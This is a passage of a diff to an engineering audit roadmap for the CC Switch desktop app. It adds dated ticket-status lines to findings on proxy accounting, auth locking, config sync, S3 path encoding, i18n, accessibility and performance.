 **Verification notes.** forward_with_retry writes the flight record as soon as forward_with_retry_inner returns, with success: result.is_ok() and the duration up to that point (forwarder.rs:451-462@pr1). commit_success counts RequestOutcome::Served (forwarder.rs:945-947). record_attempt_result(success) and record_latency are fed when the attempt is Served (forwarder.rs:613-628). For SSE responses, StreamHealthReporter::send (forwarder.rs:148-176) only sets last_error and reports to the breaker, via report_stream_failure called from response_processor.rs:865 and 951. Nothing revisits the request counters, the flight record or the latency EWMA. So ccswitch_proxy_requests_succeeded_total (metrics.rs:172), success_rate, per-provider attempt success and the flight record all say 'success' for a broken stream. The latency histogram's HELP already reads 'Time to upstream response headers' (metrics.rs:215), so it is honestly labelled and can stay. The real problems are the success accounting and the least-latency EWMA; least-latency is not selectable in the UI yet (P2-12).
@@ -3029,6 +3181,8 @@ Sources: P2-09 (verified:confirmed), P3-13 (finder-reported), B2-07 (verified:pa
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B16 (7bddffb66).
 
 **Problem.** (a) While a long request that already failed over to P2 is in flight, the user turns auto-failover off, or clicks a provider in the tray (which sets auto_failover_enabled=0). When the request succeeds, try_switch makes P2 current and overrides the explicit choice. (b) Overlapping requests that succeeded on different providers race, and the last spawned task wins regardless of order. (c) When the local current-provider setting is empty (fresh install, or cleared after an import), the first successful request is counted as a failover and rewrites the backup, the live file and the DB.
 
@@ -3075,6 +3229,8 @@ Sources: B1-09 (verified:confirmed), B1-16 (verified:confirmed), P2-10 (verified
 
 Status: main **present** · PR #1 **present** · cray present · upstream partial · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B16 (3abb90463, e0d010e76).
+
 **Problem.** While the UI polls a device code (every 8 s or more, for the life of the code), each poll blocks all proxied Copilot traffic (or all Codex OAuth traffic) for that poll's round trip. If the connection stalls, one poll freezes that traffic for up to 600 s. setInterval keeps firing during slow polls, so writers queue up and run back to back; that can provoke GitHub `slow_down`, and the backend discards the new interval. Clicking remove or logout during an in-flight token refresh waits behind the refresh, and new proxy requests queue behind that writer.
 
 **Verification notes.** auth_poll_for_account holds `.write()` on CopilotAuthState and CodexOAuthState across poll_for_token (commands/auth.rs:121,137@main; 123,139@pr1). That is 1-3 HTTPS calls on the shared client, whose total timeout is 600 s (http_client.rs:218@main, 306@pr1). Remove, set-default and logout also take write locks (auth.rs:248/255/276/283/303/307 and copilot.rs:44,73,107,121,151@pr1). No method on either manager takes &mut self (grep finds none), so exclusive access is unnecessary. Every managed-auth proxy request takes `.read()` on the same lock across token refresh and endpoint lookup (pipeline/auth.rs:78-79,103-104,134-135; forwarder.rs:1158-1161,1310@pr1). tokio's RwLock is fair, so a queued writer also blocks new readers. copilot_auth.rs:714@pr1 maps slow_down to AuthorizationPending and discards the new interval. useManagedAuth.ts:135@pr1 polls with setInterval(async) and no in-flight guard. The effect is real when an account is added, removed or logged out while the proxy carries traffic. Upstream v3.20.3 dropped the RwLock for Codex (CodexOAuthState(pub Arc<CodexOAuthManager>), commands/codex_oauth.rs:19@upstream), but Copilot and xAI still take write locks (auth.rs:168,205,352,401,435@upstream).
@@ -3120,6 +3276,8 @@ Sources: B4-03 (verified:confirmed), X2-05 (finder-reported), B8-23 (verified:co
 `improve` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B13 (cd909dd57).
 
 **Problem.** On a 429 or 529, clients never see retry-after, x-should-retry, anthropic-ratelimit-* or request-id. The Anthropic and OpenAI SDKs then fall back to blind exponential backoff, which keeps hitting a rate-limited key, and users cannot quote a provider request id in support tickets. Claude Code cannot parse an OpenAI or Gemini error envelope, so it shows a generic error. On the raw path, a 3xx from a misconfigured base URL reaches the client without its Location header.
 
@@ -3171,6 +3329,8 @@ Sources: B2-13 (verified:partially), B2-20 (verified:confirmed), P2-20 (verified
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B19 (e7067df93).
+
 **Problem.** Scenario: switch Gemini A -> B, delete MCP server 'github' in CC Switch, change Gemini CLI preferences, then switch back to A.
 - 'github' reappears in ~/.gemini/settings.json and is never removed.
 - Any settings.json edits made while B was active are reverted to A's stale snapshot. Only selectedType is rewritten afterwards.
@@ -3212,6 +3372,8 @@ Sources: B7a-02 (verified:confirmed), B7b-05 (verified:confirmed), P5-06 (finder
 `fix` · **P2** · M2 · track E (Live config and local-data integrity) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. MCP delete cleans every app with aggregated errors, user entries and enabled:false kept, Codex url-only import fixed (B19). Remaining (maintainer decision): atomic MCP upsert (current) vs partial apply.
 
 **Problem.** Suppose ~/.claude.json is temporarily unparsable (Claude Code mid-write) or contains a non-object user entry. Deleting a server removes the DB row, fails at Claude and never removes it from Codex/Gemini/OpenCode/Hermes; those live entries are orphaned and invisible in CC Switch. Enabling a server for claude+codex+gemini fails at Claude and leaves Codex and Gemini unwritten, while the DB, and the UI after reload, shows all three enabled.
 
@@ -3255,6 +3417,8 @@ Sources: B9-12 (verified:confirmed), I3-07 (finder-reported), B9-10 (verified:co
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **partial**. OMO startup import read-only, pins kept within a family, JSONC preserved, OMO backups, OPENCODE_CONFIG_DIR and macOS login-shell env (B20). Remaining: remember pins across Slim/standard switches; delete_config_file removes every candidate file; compile the macOS login-shell capture on a macOS runner.
+
 **Problem.** Consider an OpenCode user with both oh-my-openagent.jsonc and oh-my-opencode-slim.jsonc, standard active. On CC Switch's first launch the SLIM import runs last, so opencode.json ends up with only the Slim plugin and the DB marks Slim current: OpenCode silently switches agent framework. A user who pinned oh-my-opencode@3.1.0 is moved to @latest. A user who removed the plugin but kept the config gets it re-enabled. Every imported .jsonc loses its comments and key order.
 
 **Verification notes.** On main, startup (lib.rs:712-757) imported both OMO variants. import_from_local (omo.rs:295) always called write_config_to_file, which rewrote the .jsonc and called add_plugin. add_plugin (opencode_config.rs:210-245) drops every entry of both families, pinned versions included, then pushes @latest, and set_omo_provider_current deactivates the other variant. PR1 02c26ff (SVC-47) only skips the JSONC rewrite when the canonical file was imported (omo.rs:300-305). Still present on PR1: startup still imports both variants independently (lib.rs:1605-1668). import_from_local still marks the imported provider current (omo.rs:296-299). It still calls add_plugin with 'oh-my-openagent@latest' or 'oh-my-opencode-slim@latest' (omo.rs:46, 58, 304). add_plugin (opencode_config.rs:237-275) still filters out both families, pins included, before pushing @latest. Legacy-named files are still rewritten (omo.rs:307). When both files exist, Slim (imported last) wins in opencode.json and in the DB, and a pin like oh-my-opencode@3.1.0 becomes @latest.
@@ -3296,6 +3460,8 @@ Sources: B9-17 (verified:confirmed), B9-18 (verified:confirmed), P5-15 (finder-r
 `fix` · **P2** · M2 · track E (Live config and local-data integrity) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B20 (2d579899b, cc9c64bb1, 84da107f0, d6da14b98).
 
 **Problem.** A device on version N+1 writes a new meta field or a new enum variant. A device on version N downloads the dump:
 - Unknown fields are dropped.
@@ -3341,6 +3507,8 @@ Sources: B7a-06 (verified:confirmed), B7a-21 (verified:confirmed), I3-08 (finder
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B21 (35967b451).
+
 **Problem.** A profile such as 'work+home' or 'mac(office)' makes every S3 request fail with 403 SignatureDoesNotMatch. s3_status_error reports that as 'verify your Access Key ID and Secret', so users chase the wrong problem. A '#' in the profile truncates all three keys to the same object. The upload then 'succeeds', but manifest.json overwrites db.sql and every later download fails verification. The same profile works on WebDAV, because path_segments_mut encodes it correctly.
 
 **Verification notes.** Still present on PR #1. s3_key (src-tauri/src/services/s3_sync.rs:220@pr1) joins remote_root and profile verbatim, and build_object_url (services/s3.rs:64) format!s the key into the URL. The url crate leaves !$&'()*+,;=:@[] unencoded in paths, but SigV4 requires every byte outside the unreserved set to be percent-encoded in the canonical URI. The signer uses url.path() as canonical_uri (s3.rs:155); uri_encode (s3.rs:106) exists but is only applied to query parameters. A remote_root or profile containing, say, an apostrophe or parentheses therefore yields SignatureDoesNotMatch (403), and s3_status_error (s3.rs:294) misreports that as wrong credentials. '#' and '?' cut the key off into a fragment or query. validate_remote_layout (sync_protocol.rs:413) only rejects '.'/'..' segments, control characters, backslash, and '/' in the profile; S3SyncSettings::validate (settings.rs:244) adds no path checks. SVC-15 (a2c2877) is marked done but only covered header panics and dot segments. WebDAV encodes correctly through path_segments_mut (webdav.rs:65).
@@ -3380,6 +3548,8 @@ Sources: B10-08 (verified:confirmed), B10-17 (verified:confirmed), B10-22 (verif
 `fix` · **P2** · M2 · track F (Sync, backup and usage data) · severity low · effort XL · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Tombstones of live rows purged on import/restore, migration v30 resets upgraded row stamps, one table drives auto-sync (B07, B09). Remaining: maintainer approval of the row-merge design (HLC, tie-break, tombstone export, retention) before merge code.
 
 **Problem.** Today deletions propagate only by whole-snapshot replacement. A force-upload from a device that missed a deletion resurrects the row everywhere. Restoring yesterday's backup to undo a provider delete leaves a tombstone beside the restored provider. Once a row merge starts using tombstones, that provider (or one re-added by a forced download) would be deleted again. Because v22 stamped the upgrade time, the device upgraded last would win every last-writer-wins comparison. Concurrent edits tie on rev, and clock skew decides the rest.
 
@@ -3422,6 +3592,8 @@ Sources: P4-10 (spot-checked:confirmed), P4-12 (finder-reported), B10-21 (verifi
 `fix` · **P2** · M2 · track G (Frontend correctness, a11y and i18n) · severity high · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B23 (0ec64e5fb, e5c51a341, 221755f8a).
 
 **Problem.** Cancel cannot undo anything. Each keystroke has already changed the global Claude snippet, the active provider's live settings file and possibly the commonConfigEnabled flag of legacy providers. A user who experiments and then cancels ends up with different effective settings for every Claude provider that uses common config.
 
@@ -3466,6 +3638,8 @@ Sources: F1-04 (verified:confirmed), F1-08 (verified:confirmed), F1-09 (verified
 
 Status: main **present** · PR #1 **partial** · cray partial · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B24 (4719777ca).
+
 **Problem.** Any feature PR can silently drop keys from one to three locales, and only users notice. Today zh-TW is missing 30 keys and has 2 orphans. English users see Chinese text in places such as the toast after stopping the proxy ('代理服务已停止'), the 'unpriced' cell in request logs, and the failover tooltip.
 
 **Verification notes.** On main, CI's frontend job runs typecheck, format:check and test:unit only (.github/workflows/ci.yml:47-54@main). zh-TW is missing 30 en keys and has 2 orphans (flattened src/i18n/locales/*.json@main). proxy.server.stopped and usage.unpriced are absent from en.json, while useProxyStatus.ts:72@main uses defaultValue '代理服务已停止'. PR #1 added tests/i18n/localeParity.test.ts (keys and placeholders), tests/i18n/keyUsage.test.ts (literal keys exist in en.json) and a `pnpm i18n:check` CI step (ci.yml:97-98@pr1), and its locales are now at parity. However, there is no CJK defaultValue check: about 190 `defaultValue: "<CJK>"` remain in src@pr1. Cray has localeParity/usedKeysExist tests; upstream has none.
@@ -3509,6 +3683,8 @@ Sources: F5-10 (spot-checked:confirmed), F5-09 (finder-reported), F5-11 (finder-
 `fix` · **P2** · M2 · track G (Frontend correctness, a11y and i18n) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B23 (4e6d76de0, e5c51a341, 221755f8a).
 
 **Problem.** Preset defects reach users. Each one in this report was found by hand, and every other change touches 5 or more preset files.
 
@@ -3558,6 +3734,8 @@ Sources: F5-20 (spot-checked:confirmed), F5-01 (finder-reported), F5-02 (finder-
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B24 (08d1a4b5c, c686e1856, 6f53e8b7e).
+
 **Problem.** The highest-risk new behaviours (optimistic switch/delete with Undo, event-driven invalidation) pass green tests while broken.
 
 **Verification notes.** tests/hooks/optimisticProviderMutations.test.tsx@pr1 mocks @/lib/api (:23) and stubs queryClient.invalidateQueries with mockResolvedValue (:44), so refetch-over-optimistic-state and overlapping mutations cannot be observed. CloudSyncPanel.parity.test.tsx has 7 vi.mock calls, WorkspaceEditors.test.tsx 5 and ProviderCommandPalette.test.tsx 3. tests/msw already provides handlers, invokeRecorder and tauriMocks. 22 test files mock exactly '@/lib/api' (29 counting submodules), against the 25 in the roadmap note for TEST-12 (PARTIAL). No test covers overlapping switches.
@@ -3599,6 +3777,8 @@ Sources: P7-14 (spot-checked:confirmed), F3-10 (verified:confirmed), F4-22 (veri
 `refactor` · **P1** · M3 · track G (Frontend correctness, a11y and i18n) · severity high · effort XL · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. First increment: i18n.rs owns locale selection, structured AppError payloads render localized, backend error-key test (B25). Remaining: move 184 allowlisted localized keys to localized_with and translate them; migrate commands still returning String; remove frontend error text matching.
 
 **Problem.** Every backend error reaches users as a raw mixed-language string ('中文 (English)') whatever the UI language. Translations can only be added through string matching that breaks silently when backend wording changes. The UI also cannot attach error-specific actions (retry, open settings, show path) to a stable code.
 
@@ -3648,6 +3828,8 @@ Sources: X4-07 (spot-checked:confirmed), X4-08 (finder-reported), X4-06 (finder-
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **partial**. First increment: blocking sync work off the async workers, plaintext dropped after sealing, sync export memory independent of log tables (B22). Remaining: stream artifacts through temp files with a chunked AEAD (manifest v5) for the RSS < 64 MB criterion.
+
 **Problem.** Peak memory is about twice the skills zip size on both encrypted upload and download, up to roughly 1 GB at the cap, in a desktop process that also hosts the proxy. The synchronous apply step also blocks a runtime worker. Typical skills zips are small, so this mainly affects users with large skill folders.
 
 **Verification notes.** build_snapshot reads the whole skills zip with fs::read and seals copies while the plaintext bindings are still in scope (src-tauri/src/services/sync_protocol.rs:157-167@pr1). The cap is MAX_SYNC_ARTIFACT_BYTES=512 MB (sync_protocol.rs:47@pr1). download_snapshot_inner holds both downloaded artifacts in Vecs, then calls open_artifact (which owns and drops each ciphertext after decrypting) and runs the synchronous apply_snapshot inside the async fn (services/sync_transport.rs:451-457@pr1). The WebDAV GET accumulates the body up to the cap (services/webdav.rs:297-311@pr1), and seal is one-shot XChaCha20-Poly1305 (secrets/envelope.rs:243@pr1). SVC-36 is SKIPPED in the roadmap. Main, cray and upstream also fs::read the zip (sync_protocol.rs:123@main/cray, :171@upstream) without encryption.
@@ -3683,6 +3865,8 @@ Sources: P4-11 (spot-checked:confirmed), X2-08 (finder-reported)
 `improve` · **P2** · M3 · track G (Frontend correctness, a11y and i18n) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B27 (788f3bcdf, 7d2fa1a7e).
 
 **Problem.** Screen-reader users are not told that a modal opened and can tab into the hidden list. Keyboard focus stays on the trigger behind the panel and is lost to <body> on close. Shortcuts change UI the user cannot see.
 
@@ -3729,6 +3913,8 @@ Sources: F1-13 (verified:confirmed), P7-09 (finder-reported), P7-10 (finder-repo
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B22 (01edb8bbb).
+
 **Problem.** Backups at startup and at every interval, Safety backups before each import or restore, and full exports stall every main-connection user and the usage writer. The stall lasts as long as a whole-file copy and grows with the log table. A Safety backup taken before an import also postpones the next Auto backup by a full interval.
 
 **Verification notes.** Only the sync export was narrowed to config rows (DB-43). Periodic, Safety and PreMigration backups and the full export still copy the whole file, logs included, while holding the main connection mutex. periodic_backup_if_needed uses the newest .db file of any kind to decide whether a backup is due.
@@ -3767,6 +3953,8 @@ Sources: P4-14 (finder-reported), B6-11 (verified:confirmed), P4-04 (finder-repo
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B26 (23dfcd67c).
+
 **Problem.** Bookkeeping cost grows with the number of configured providers: with 40 Claude providers, the existence check alone runs 41 statements. Every statement re-acquires the global DB mutex, so request latency rises whenever the UI or a background sync touches the DB. Healthy steady-state traffic still writes provider_health on every request.
 
 **Verification notes.** On main, get_effective_current_provider loads all providers just to run contains_key (src-tauri/src/settings.rs:1008-1011@main), and select_providers then calls get_provider_by_id (proxy/provider_router.rs:84-91@main). Cray (settings.rs:1035) and upstream (settings.rs:1051) are the same. PR #1 (PERF-05, PROXY-04, DB-21) added a per-app ProxyRequestSnapshot cache, invalidated by update_hook generation and a TTL (database/request_cache.rs:1-40@pr1), used by provider_router and record_result (provider_router.rs:193@pr1). That removes the N+1 and repeated config reads. However, record_result still writes provider_health on every request, including healthy successes, as one atomic upsert on spawn_blocking (provider_router.rs:208-214; database/dao/proxy.rs:622-662@pr1).
@@ -3803,6 +3991,8 @@ Sources: X2-03 (spot-checked:confirmed), X2-17 (finder-reported), X2-14 (finder-
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B27 (828039b82, 7d2fa1a7e).
+
 **Problem.** Cold-start parse and execute cost grows with every shell-level feature. Without a budget, regressions like this go unnoticed.
 
 **Verification notes.** routes.tsx code-splits every page except providers (PERF-15). The shell still imports the 1106-line DeepLinkImportDialog with its BundleConfirmation/PublisherBadge, the onboarding wizard (shown once), the command palette (cmdk) and KeyboardShortcutsDialog. All of them render nothing until an event or shortcut. vite.config.ts manualChunks handles codemirror and recharts, but no CI step fails when the entry chunk grows.
@@ -3836,6 +4026,8 @@ Sources: P7-16 (finder-reported), F5-12 (finder-reported)
 `improve` · **P2** · M3 · track H (Platform, performance and developer experience) · severity medium · effort L · applies to `main`
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked
+
+Ticket status (2026-12-16): **done**. Done in B27 (9bf9e2fa6, 7d2fa1a7e).
 
 **Problem.** User crash reports cannot be symbolicated. Recoverable task panics look like crashes. crash.log grows without limit. Rust-based child CLIs such as Codex start printing backtraces.
 
@@ -3877,6 +4069,8 @@ Sources: X4-12 (finder-reported), X4-13 (finder-reported), B8-22 (verified:parti
 `fix` · **P2** · M3 · track H (Platform, performance and developer experience) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B11 (cbb1913cb).
 
 **Problem.** 'Open terminal' in a project directory whose path contains & ( ) or CJK characters fails with 'The system cannot find the path specified' and exits the batch. If the Windows profile or temp path contains such characters, --settings points to a non-existent file, so claude starts without the provider config. This is likely for the app's Chinese-speaking users.
 
@@ -3922,6 +4116,8 @@ Sources: X4-05 (spot-checked:confirmed), X4-16 (finder-reported), X4-14 (finder-
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B28 (d2dc65bdc). P2-17 per-key cooldown UI and key attribution carried forward.
+
 **Problem.** PRODUCT-13 is reported DONE, but users can't create a model rule or choose least-latency or cheapest. Users who set strategy, sticky sessions or weights with failover off see no effect and no explanation.
 
 **Verification notes.** The backend has LeastLatency, Cheapest and model_rules (routing.rs:60-89,157-158@pr1; commit 8b051275e). But src/types/proxy.ts:141-154@pr1 declares only three strategies and no modelRules, and RoutingConfigPanel offers only priority, roundRobin and weighted (RoutingConfigPanel.tsx:75-94). Nothing in src/ references modelRules, leastLatency, cheapest or import_external_config (commands/external_import.rs:162-170 has no caller, not even in bindings.ts). STATUS.md:517 marks PRODUCT-13 DONE, although its acceptance (a rule routes to the cheapest provider and the log names the rule) cannot be reached by users. The trace does record routingRule (forwarder.rs:290-294). Correction on the gating part: ProxyTabContent's failoverDisabled (ProxyTabContent.tsx:209-210) means '!isRunning || !takeover', not the per-app auto-failover flag. With auto_failover_enabled off, strategy, sticky sessions and rules indeed do nothing (provider_router.rs:72-80,105-114; routing.rs:373-375). maxConcurrentPerProvider still applies (forwarder.rs:543-567), so only the strategy, sticky, weights and rules controls should be gated, and on auto_failover_enabled.
@@ -3962,6 +4158,8 @@ Sources: P2-12 (verified:partially), P2-17 (verified:confirmed), P2-16 (verified
 `refactor` · **P3** · M3 · track G (Frontend correctness, a11y and i18n) · severity high · effort XL · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004, CCS-087
+
+Ticket status (2026-12-16): **partial**. First increment: vendor registry (src/config/vendors) for PackyCode, AIGoCode and Cubence with per-app snapshots (B28). Remaining: move the other shared vendors, per-vendor model lists and protocol facts, single-source model ids, vendor hosts out of src-tauri, promotion expiry dates.
 
 **Problem.** Each vendor change costs up to 7 manual edits. Per-client URL and auth rules are rederived by hand every time, which is the root cause of most correctness findings in this area. Reviewers cannot see whether all apps were updated.
 
@@ -4004,6 +4202,8 @@ Sources: F5-17 (spot-checked:confirmed), F5-16 (finder-reported), P5-16 (finder-
 `refactor` · **P3** · M3 · track H (Platform, performance and developer experience) · severity medium · effort L · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. First increment: specta-typed commands with an allowlist ratchet for untyped ones (B25). Remaining: type the 182 allowlisted commands, replace generate_handler!, remove or wire 26 uncalled commands; maintainer dismisses two CodeQL false positives on the command lists.
 
 **Problem.** Every new command must be added to two Rust lists and, if untyped, to a hand-written TS wrapper. Drift between the TS wrapper and the Rust signature is only caught at runtime. Porting upstream's ~20 new commands (Pi, xAI OAuth, models.dev, ...) will add more untyped commands unless the registry changes first.
 
@@ -4052,6 +4252,8 @@ Sources: P6-08 (spot-checked:confirmed), P6-09 (finder-reported), B8-21 (verifie
 `improve` · **P3** · M3 · track H (Platform, performance and developer experience) · severity medium · effort XL · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004, CCS-099
+
+Ticket status (2026-12-16): **partial**. Quick win and first decoupling step: ccs shipped and checked in release artifacts, CLI guarded against commands/tauri (B29, review fixes). Remaining: cc-switch-core crate without tauri, ccs writes delegated to the running app, ccs on PATH on macOS/Windows, full CLI tests against the release binary.
 
 **Problem.** On a headless Linux server, a ccs built from this crate needs libwebkit2gtk-4.1, gtk3 and similar shared libraries just to print `ccs list`. Users of the desktop app get no ccs at all, so PRODUCT-10/11 reach almost no one. The binary is also another 100+ MB link of the full crate on every CI build.
 
